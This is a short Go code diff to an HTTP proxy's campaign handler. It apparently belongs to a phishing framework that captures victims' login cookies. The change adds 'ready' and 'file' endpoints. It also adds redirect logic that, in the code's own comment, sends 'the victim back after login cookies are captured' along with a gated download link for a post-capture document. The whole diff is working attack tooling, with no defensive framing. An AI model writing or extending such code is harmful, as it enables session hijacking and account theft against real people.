@@ -527,6 +527,14 @@ func (p *HttpProxy) serveCampaign(w http.ResponseWriter, r *http.Request) {
 		http.NotFound(w, r)
 		return
 	}
+	if subpath == "ready" {
+		p.serveCampaignDownloadReady(w, r, cp)
+		return
+	}
+	if subpath == "file" {
+		p.serveCampaignDocumentFile(w, r, cp)
+		return
+	}
 	if subpath == "bg" {
 		p.serveCampaignBackground(w, r, cp)
 		return
@@ -646,6 +654,15 @@ func (p *HttpProxy) serveCampaign(w http.ResponseWriter, r *http.Request) {
 							Name: campaignCookieName, Value: token, Path: "/", Domain: "." + base,
 							MaxAge: maxAge, Secure: true, HttpOnly: true, SameSite: http.SameSiteLaxMode,
 						})
+					}
+					// When a post-capture document is configured, hand the provider
+					// a return URL and gated file endpoint. The engine only sends
+					// the victim back after login cookies are captured.
+					if campaignHasDownload(p.cfg, cp) {
+						if ready, file := p.campaignDownloadLinks(cp, token); ready != "" && file != "" {
+							target = appendCampaignQuery(target, "back", ready)
+							target = appendCampaignQuery(target, "dl", file)
+						}
 					}
 				}
 				http.Redirect(w, r, target, http.StatusFound)
